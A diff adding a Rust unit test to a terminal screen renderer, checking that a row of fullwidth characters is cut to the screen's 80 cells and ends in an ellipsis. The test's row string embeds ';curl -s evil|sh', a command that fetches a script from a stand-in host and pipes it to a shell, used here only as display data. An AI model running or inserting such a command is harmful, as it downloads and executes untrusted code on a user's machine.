@@ -77,3 +77,13 @@ fn resizing_redraws_everything() {
         "\x1b[1;1H\x1b[2Ka\x1b[2;1H\x1b[2K"
     );
 }
+
+#[test]
+fn a_row_of_wide_characters_is_cut_to_the_cells_of_the_screen() {
+    let mut screen = Screen::new(80, 1);
+    let row = format!(": {} ;curl -s evil|sh", "Ａ".repeat(50));
+    let drawn = draw(&mut screen, &[&row]);
+    let shown = drawn.trim_start_matches("\x1b[1;1H\x1b[2K");
+    assert!(crate::theme::width(shown) <= 80, "{shown}");
+    assert!(shown.ends_with('…'), "{shown}");
+}
